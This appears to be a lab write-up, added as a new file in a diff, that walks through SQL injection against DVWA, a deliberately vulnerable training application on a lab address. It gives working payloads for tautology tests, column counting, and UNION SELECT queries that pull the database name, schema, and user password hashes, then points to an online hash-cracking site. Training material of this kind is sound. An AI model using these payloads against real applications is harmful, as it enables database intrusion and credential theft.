@@ -1,0 +1,87 @@
+Part 1: Exploit an SQL Injection Vulnerability on DVWA
+Part 2: Research SQL Injection Mitigation
+
+SQL injection is a common attack used by hackers to exploit SQL database-driven web applications.
+This type of attack involves inserting malicious SQL code or statements into an input field or URL with the goal of reveling or manipulating the database contents,
+causing repudiation system issues, or spoofing identities.
+In this part we will exploit a SQL vulnerability on the DVWA.
+Step 1: Prepare DVWA for SQL Injection Exploit.
+Open your browser and navigate to the DVWA at http://10.6.6.13.
+Enter the credentials: admin / password.
+Set DVWA to Low Security.
+Click DVWA Security in the left pane.
+Change the security level to Low and click Submit.
+Step 2: Check DVWA to see if a SQL Injection Vulnerability is Present.
+Click SQL Injection in the left pane.
+In the User ID: field type ' OR 1=1 # and click Submit.
+The output confirms that there is a vulnerability present that permits execution of SQL statements that are entered directly into input fields
+Step 3: Check for Number of Fields in the Query.
+In the User ID: field type 1' ORDER BY 1 # and click Submit.
+You should receive the following output:
+
+ID: 1' ORDER BY 1#
+First name: admin
+Surname: admin
+In the User ID: field type 1' ORDER BY 2 # and click Submit.
+You should receive the following output:
+
+ID: 1' ORDER BY 2#
+First name: admin
+Surname: admin
+In the User ID: field type 1' ORDER BY 3 # and click Submit.
+This time you should receive the error Unknown column '3' in 'order clause'.
+
+Because the third string returned an error, this tells us the query involves two fields. This is useful information to know as you continue your exploit.
+
+Step 5: Determine the database name.
+So far we have learned that the database is vulnerable, the query involves two fields, and the DDMS is MySQL 5.5.58.
+
+Next, we will attempt obtain more schema information about the database.
+
+In the User ID: field type 1' OR 1=1 UNION SELECT 1, DATABASE()# and click Submit.
+
+At the end of the output, you should see the following result:
+
+ID: 1’ OR 1=1 UNION SELECT 1, DATABASE()#
+First name: 1
+Surname: dvwa
+This means the name of the database is dvwa.
+
+  
+Step 6: Retrieve table Names from the dvwa database.
+In the User ID: field type:
+1' OR 1=1 UNION SELECT 1,table_name FROM information_schema.tables WHERE table_type='base table' AND table_schema='dvwa'#
+Click Submit.
+The output with First Name: 1 is the table information.
+Step 7: Retrieve column names from the users table.
+we will now discover the field names in the users table. This will help  to find information that is useful for the pentest.
+
+In the User ID: field type:
+1' OR 1=1 UNION SELECT 1,column_name FROM information_schema.columns WHERE table_name='users'#
+Click Submit.
+
+
+Step 8: Retrieve the user credentials.
+This query will retrieve the users and passwords.
+
+In the User ID: field type:
+1' OR 1=1 UNION SELECT user, password FROM users #
+Click Submit.
+
+Step 9: Hack the password hashes. with https://crackstation.net.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
